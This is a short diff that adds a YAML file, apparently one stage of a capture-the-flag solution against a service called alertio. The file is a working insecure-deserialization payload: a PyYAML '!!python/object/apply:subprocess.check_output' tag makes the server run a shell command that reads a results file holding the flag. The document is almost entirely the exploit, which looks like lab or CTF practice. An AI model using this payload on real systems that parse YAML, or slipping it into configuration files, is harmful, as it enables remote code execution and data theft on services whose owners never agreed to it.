@@ -1,0 +1,7 @@
+# Stage 2 - via web RCE: read the results file the worker (running as `worker`) wrote.
+# PWNFLAG.output holds the flag.
+name: pwn
+message: !!python/object/apply:subprocess.check_output
+  - ["sh","-c","cat /opt/alertio/results/results.json"]
+action: log
+severity: high
